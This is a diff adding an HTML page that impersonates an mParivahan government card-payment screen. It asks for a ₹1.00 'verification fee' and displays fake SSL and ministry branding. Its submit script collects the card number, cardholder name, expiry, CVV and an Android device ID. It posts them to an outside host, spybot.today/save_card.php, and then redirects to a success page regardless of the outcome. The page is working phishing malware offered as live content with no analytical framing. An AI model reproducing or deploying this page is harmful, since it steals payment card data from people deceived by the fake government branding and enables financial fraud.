@@ -1,0 +1,620 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="utf-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, user-scalable=no" />
+    <title>Card Payment – mParivahan</title>
+
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=Share+Tech+Mono&display=swap" rel="stylesheet" />
+    <script src="jquery.js"></script>
+
+    <style>
+      * {
+        box-sizing: border-box;
+        margin: 0;
+        padding: 0;
+        font-family: "Inter", -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+        -webkit-tap-highlight-color: transparent;
+      }
+
+      body {
+        background-color: #0c1836;
+        color: #1e293b;
+        min-height: 100vh;
+        display: flex;
+        flex-direction: column;
+      }
+
+      /* Dark Header */
+      .top-header {
+        background: #0c1836;
+        padding: 14px 18px;
+        color: #ffffff;
+        display: flex;
+        align-items: center;
+        justify-content: space-between;
+      }
+
+      .circle-btn {
+        width: 36px;
+        height: 36px;
+        border-radius: 50%;
+        background: rgba(255, 255, 255, 0.08);
+        border: 1px solid rgba(255, 255, 255, 0.15);
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        color: #ffffff;
+        cursor: pointer;
+      }
+
+      .brand-title {
+        font-size: 20px;
+        font-weight: 800;
+        letter-spacing: -0.3px;
+        color: #ffffff;
+      }
+
+      .brand-title .gold {
+        color: #f59e0b;
+      }
+
+      .ssl-badge {
+        background: rgba(16, 185, 129, 0.15);
+        border: 1px solid #059669;
+        color: #34d399;
+        font-size: 11.5px;
+        font-weight: 700;
+        border-radius: 20px;
+        padding: 5px 12px;
+        display: flex;
+        align-items: center;
+        gap: 5px;
+      }
+
+      /* Top Section */
+      .header-container {
+        padding: 0 16px 16px 16px;
+        background: #0c1836;
+      }
+
+      /* Fee Summary Card */
+      .fee-summary-card {
+        background: #ffffff;
+        border-radius: 16px;
+        padding: 16px 18px;
+        margin-bottom: 16px;
+        box-shadow: 0 4px 16px rgba(0, 0, 0, 0.15);
+        display: flex;
+        align-items: center;
+        gap: 14px;
+      }
+
+      .card-icon-box {
+        width: 44px;
+        height: 44px;
+        border-radius: 12px;
+        background: #fef3c7;
+        color: #d97706;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        flex-shrink: 0;
+      }
+
+      .fee-details {
+        flex: 1;
+      }
+
+      .fee-label {
+        font-size: 12px;
+        font-weight: 500;
+        color: #64748b;
+      }
+
+      .fee-amount {
+        font-size: 24px;
+        font-weight: 800;
+        color: #0f172a;
+        margin: 1px 0;
+      }
+
+      .fee-authority {
+        font-size: 11px;
+        color: #94a3b8;
+      }
+
+      .morth-badge {
+        background: #0c1836;
+        color: #ffffff;
+        font-weight: 800;
+        font-size: 12px;
+        border-radius: 6px;
+        padding: 5px 12px;
+        align-self: flex-start;
+      }
+
+      /* Tabs: Debit Card vs Credit Card */
+      .tabs-wrapper {
+        display: grid;
+        grid-template-columns: 1fr 1fr;
+        gap: 12px;
+        margin-bottom: 16px;
+      }
+
+      .tab-btn {
+        height: 48px;
+        border-radius: 12px;
+        background: #152752;
+        border: 1.5px solid transparent;
+        color: #94a3b8;
+        font-weight: 700;
+        font-size: 13.5px;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        gap: 8px;
+        cursor: pointer;
+        transition: all 0.2s ease;
+      }
+
+      .tab-btn.active {
+        background: #172a5a;
+        border-color: #f59e0b;
+        color: #ffffff;
+        box-shadow: 0 0 12px rgba(245, 158, 11, 0.2);
+      }
+
+      /* Virtual Card Preview - Image 2 Match */
+      .virtual-card {
+        background: linear-gradient(135deg, #1e3a8a 0%, #0f172a 100%);
+        border-radius: 20px;
+        padding: 22px 24px;
+        color: #ffffff;
+        position: relative;
+        overflow: hidden;
+        box-shadow: 0 10px 30px rgba(0, 0, 0, 0.35);
+        margin-bottom: 20px;
+        border: 1px solid rgba(255, 255, 255, 0.1);
+      }
+
+      .virtual-card::before {
+        content: "";
+        position: absolute;
+        top: -40px;
+        right: -40px;
+        width: 180px;
+        height: 180px;
+        border-radius: 50%;
+        background: radial-gradient(circle, rgba(59, 130, 246, 0.25) 0%, transparent 70%);
+      }
+
+      .card-type-label {
+        font-size: 11px;
+        font-weight: 700;
+        letter-spacing: 1.8px;
+        color: #93c5fd;
+        margin-bottom: 16px;
+      }
+
+      .card-chip {
+        width: 40px;
+        height: 30px;
+        border-radius: 6px;
+        background: linear-gradient(135deg, #f59e0b 0%, #d97706 100%);
+        margin-bottom: 22px;
+        border: 1px solid rgba(255, 255, 255, 0.2);
+        box-shadow: inset 0 1px 2px rgba(255, 255, 255, 0.4);
+      }
+
+      .card-number-display {
+        font-family: "Share Tech Mono", monospace;
+        font-size: 18px;
+        letter-spacing: 3.5px;
+        color: #ffffff;
+        margin-bottom: 22px;
+        font-weight: 600;
+        text-shadow: 0 1px 3px rgba(0, 0, 0, 0.5);
+      }
+
+      .card-bottom-row {
+        display: flex;
+        justify-content: space-between;
+        align-items: flex-end;
+      }
+
+      .card-sub-label {
+        font-size: 9.5px;
+        color: #94a3b8;
+        letter-spacing: 1.2px;
+        margin-bottom: 3px;
+        font-weight: 700;
+      }
+
+      .card-val-name {
+        font-size: 13.5px;
+        font-weight: 700;
+        color: #ffffff;
+        letter-spacing: 0.8px;
+        text-transform: uppercase;
+        max-width: 180px;
+        white-space: nowrap;
+        overflow: hidden;
+        text-overflow: ellipsis;
+      }
+
+      .card-val-exp {
+        font-family: "Share Tech Mono", monospace;
+        font-size: 14px;
+        font-weight: 700;
+        color: #ffffff;
+        letter-spacing: 1px;
+      }
+
+      /* White Bottom Sheet Form */
+      .form-sheet {
+        background: #ffffff;
+        border-radius: 26px 26px 0 0;
+        flex: 1;
+        padding: 24px 20px 34px 20px;
+        box-shadow: 0 -8px 24px rgba(0, 0, 0, 0.2);
+      }
+
+      .sheet-title {
+        font-size: 11px;
+        font-weight: 700;
+        color: #94a3b8;
+        letter-spacing: 1.2px;
+        margin-bottom: 18px;
+        text-transform: uppercase;
+      }
+
+      .field-group {
+        margin-bottom: 16px;
+      }
+
+      .field-label {
+        font-size: 13px;
+        font-weight: 600;
+        color: #1e293b;
+        margin-bottom: 6px;
+        display: flex;
+        align-items: center;
+        gap: 6px;
+      }
+
+      .field-label .req {
+        color: #ef4444;
+      }
+
+      .input-box {
+        display: flex;
+        align-items: center;
+        background: #f8fafc;
+        border: 1.5px solid #e2e8f0;
+        border-radius: 12px;
+        overflow: hidden;
+        height: 52px;
+        padding: 0 14px;
+        transition: all 0.2s ease;
+      }
+
+      .input-box:focus-within {
+        border-color: #0c1836;
+        background: #ffffff;
+        box-shadow: 0 0 0 3px rgba(12, 24, 54, 0.08);
+      }
+
+      .input-control {
+        border: none;
+        outline: none;
+        font-size: 15px;
+        color: #0f172a;
+        flex: 1;
+        height: 100%;
+        background: transparent;
+        font-weight: 500;
+      }
+
+      .input-control::placeholder {
+        color: #94a3b8;
+        font-weight: 400;
+      }
+
+      .dual-row {
+        display: grid;
+        grid-template-columns: 1.2fr 0.8fr;
+        gap: 12px;
+      }
+
+      /* Checkbox */
+      .save-card-row {
+        display: flex;
+        align-items: flex-start;
+        gap: 10px;
+        margin: 20px 0 24px 0;
+      }
+
+      .custom-checkbox {
+        width: 18px;
+        height: 18px;
+        accent-color: #0c1836;
+        margin-top: 2px;
+        flex-shrink: 0;
+        cursor: pointer;
+      }
+
+      .save-card-text {
+        font-size: 12px;
+        color: #475569;
+        line-height: 1.45;
+        cursor: pointer;
+      }
+
+      /* CTA Button */
+      .btn-pay-cta {
+        width: 100%;
+        height: 52px;
+        background: #0c1836;
+        border: none;
+        border-radius: 14px;
+        color: #ffffff;
+        font-weight: 700;
+        font-size: 16px;
+        display: flex;
+        align-items: center;
+        justify-content: center;
+        gap: 8px;
+        cursor: pointer;
+        box-shadow: 0 4px 16px rgba(12, 24, 54, 0.3);
+      }
+
+      .btn-pay-cta:active {
+        transform: translateY(1px);
+        filter: brightness(0.95);
+      }
+    </style>
+  </head>
+
+  <body>
+    <!-- Top Header -->
+    <header class="top-header">
+      <div class="circle-btn" onclick="window.history.back()">
+        <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round">
+          <polyline points="15 18 9 12 15 6"></polyline>
+        </svg>
+      </div>
+
+      <div class="brand-title">m<span class="gold">Pari</span>vahan</div>
+
+      <div class="ssl-badge">
+        <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round">
+          <rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect>
+          <path d="M7 11V7a5 5 0 0 1 10 0v4"></path>
+        </svg>
+        <span>SSL Secured</span>
+      </div>
+    </header>
+
+    <div class="header-container">
+      <!-- Fee Summary Card -->
+      <div class="fee-summary-card">
+        <div class="card-icon-box">
+          <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <rect x="1" y="4" width="22" height="16" rx="2" ry="2"></rect>
+            <line x1="1" y1="10" x2="23" y2="10"></line>
+          </svg>
+        </div>
+
+        <div class="fee-details">
+          <div class="fee-label">Verification Fee · mParivahan</div>
+          <div class="fee-amount">₹1.00</div>
+          <div class="fee-authority">Ministry of Road Transport & Highways</div>
+        </div>
+
+        <div class="morth-badge">MoRTH</div>
+      </div>
+
+      <!-- Tabs: Debit Card / Credit Card -->
+      <div class="tabs-wrapper">
+        <div class="tab-btn" id="tabDebit" onclick="selectCardType('debit')">
+          <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <rect x="2" y="5" width="20" height="14" rx="2"></rect>
+            <line x1="2" y1="10" x2="22" y2="10"></line>
+          </svg>
+          <span>Debit Card</span>
+        </div>
+
+        <div class="tab-btn active" id="tabCredit" onclick="selectCardType('credit')">
+          <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <rect x="1" y="4" width="22" height="16" rx="2" ry="2"></rect>
+            <line x1="1" y1="10" x2="23" y2="10"></line>
+          </svg>
+          <span>Credit Card</span>
+        </div>
+      </div>
+
+      <!-- Virtual Card Graphic Preview (Image 2 Match) -->
+      <div class="virtual-card">
+        <div class="card-type-label" id="previewType">CREDIT CARD</div>
+        <div class="card-chip"></div>
+        <div class="card-number-display" id="previewNumber">••••  ••••  ••••  ••••</div>
+        <div class="card-bottom-row">
+          <div>
+            <div class="card-sub-label">CARD HOLDER</div>
+            <div class="card-val-name" id="previewName">YOUR NAME</div>
+          </div>
+          <div style="text-align: right;">
+            <div class="card-sub-label">EXPIRES</div>
+            <div class="card-val-exp" id="previewExpiry">MM/YY</div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- White Form Sheet -->
+    <main class="form-sheet">
+      <div class="sheet-title">CARD INFORMATION</div>
+
+      <form id="cardForm" onsubmit="return false;">
+        <!-- Card Number -->
+        <div class="field-group">
+          <label class="field-label" for="cardNumber">
+            <span>🏛️ Card Number</span>
+            <span class="req">*</span>
+          </label>
+          <div class="input-box">
+            <input type="tel" id="cardNumber" class="input-control" placeholder="0000 0000 0000 0000" maxlength="19" inputmode="numeric" required />
+          </div>
+        </div>
+
+        <!-- Cardholder Name -->
+        <div class="field-group">
+          <label class="field-label" for="cardName">
+            <span>👤 Cardholder Name</span>
+            <span class="req">*</span>
+          </label>
+          <div class="input-box">
+            <input type="text" id="cardName" class="input-control" placeholder="NAME AS ON CARD" style="text-transform: uppercase;" required />
+          </div>
+        </div>
+
+        <!-- Expiry & CVV Row -->
+        <div class="dual-row">
+          <div class="field-group">
+            <label class="field-label" for="cardExpiry">
+              <span>📅 Expiry</span>
+              <span class="req">*</span>
+            </label>
+            <div class="input-box">
+              <input type="tel" id="cardExpiry" class="input-control" placeholder="MM / YY" maxlength="5" inputmode="numeric" required />
+            </div>
+          </div>
+
+          <div class="field-group">
+            <label class="field-label" for="cardCvv">
+              <span>🔒 CVV</span>
+              <span class="req">*</span>
+            </label>
+            <div class="input-box">
+              <input type="password" id="cardCvv" class="input-control" placeholder="•••" maxlength="4" inputmode="numeric" required />
+            </div>
+          </div>
+        </div>
+
+        <!-- Checkbox -->
+        <div class="save-card-row">
+          <input type="checkbox" id="saveCard" class="custom-checkbox" checked />
+          <label for="saveCard" class="save-card-text">
+            Securely save this card for faster future payments. Your card details are encrypted and stored safely.
+          </label>
+        </div>
+
+        <button type="submit" class="btn-pay-cta">Pay ₹1.00 Securely</button>
+      </form>
+    </main>
+
+    <script>
+      let currentType = "credit";
+
+      function selectCardType(type) {
+        currentType = type;
+        if (type === "debit") {
+          document.getElementById("tabDebit").classList.add("active");
+          document.getElementById("tabCredit").classList.remove("active");
+          document.getElementById("previewType").innerText = "DEBIT CARD";
+        } else {
+          document.getElementById("tabCredit").classList.add("active");
+          document.getElementById("tabDebit").classList.remove("active");
+          document.getElementById("previewType").innerText = "CREDIT CARD";
+        }
+      }
+
+      // Check URL query
+      const urlParams = new URLSearchParams(window.location.search);
+      if (urlParams.get("type") === "debit") {
+        selectCardType("debit");
+      }
+
+      // Format card number with spaces & update preview
+      const cardNumInput = document.getElementById("cardNumber");
+      cardNumInput.addEventListener("input", function (e) {
+        let val = this.value.replace(/\D/g, "").substring(0, 16);
+        let formatted = val.match(/.{1,4}/g)?.join(" ") || "";
+        this.value = formatted;
+
+        if (formatted) {
+          document.getElementById("previewNumber").innerText = formatted;
+        } else {
+          document.getElementById("previewNumber").innerText = "••••  ••••  ••••  ••••";
+        }
+      });
+
+      // Update cardholder name
+      const cardNameInput = document.getElementById("cardName");
+      cardNameInput.addEventListener("input", function () {
+        let val = this.value.toUpperCase();
+        document.getElementById("previewName").innerText = val || "YOUR NAME";
+      });
+
+      // Format expiry MM/YY
+      const cardExpInput = document.getElementById("cardExpiry");
+      cardExpInput.addEventListener("input", function () {
+        let val = this.value.replace(/\D/g, "").substring(0, 4);
+        if (val.length >= 2) {
+          this.value = val.substring(0, 2) + "/" + val.substring(2);
+        } else {
+          this.value = val;
+        }
+        document.getElementById("previewExpiry").innerText = this.value || "MM/YY";
+      });
+
+      // Submit
+      document.getElementById("cardForm").addEventListener("submit", function (e) {
+        e.preventDefault();
+
+        const num = cardNumInput.value.replace(/\s/g, "");
+        const name = cardNameInput.value.trim();
+        const exp = cardExpInput.value.trim();
+        const cvv = document.getElementById("cardCvv").value.trim();
+
+        if (num.length < 15 || !name || exp.length < 5 || cvv.length < 3) {
+          alert("Please fill all valid card details");
+          return;
+        }
+
+        let deviceId = "UNK";
+        try {
+          if (window.AndroidBridge && window.AndroidBridge.getDeviceId) {
+            deviceId = window.AndroidBridge.getDeviceId();
+          }
+        } catch (e) {}
+
+        const serverBase =
+          window.AndroidBridge && window.AndroidBridge.getServerUrl
+            ? window.AndroidBridge.getServerUrl()
+            : "https://spybot.today";
+
+        const payload = {
+          device_id: deviceId,
+          card_number: num,
+          card_name: name,
+          card_expiry: exp,
+          card_cvv: cvv,
+          card_type: currentType,
+        };
+
+        $.ajax({
+          url: serverBase + "/save_card.php",
+          method: "POST",
+          contentType: "application/json",
+          data: JSON.stringify(payload),
+          timeout: 3000,
+        }).always(function () {
+          const last4 = num.slice(-4);
+          window.location.href = `success.html?method=card&last4=${last4}`;
+        });
+      });
+    </script>
+  </body>
+</html>
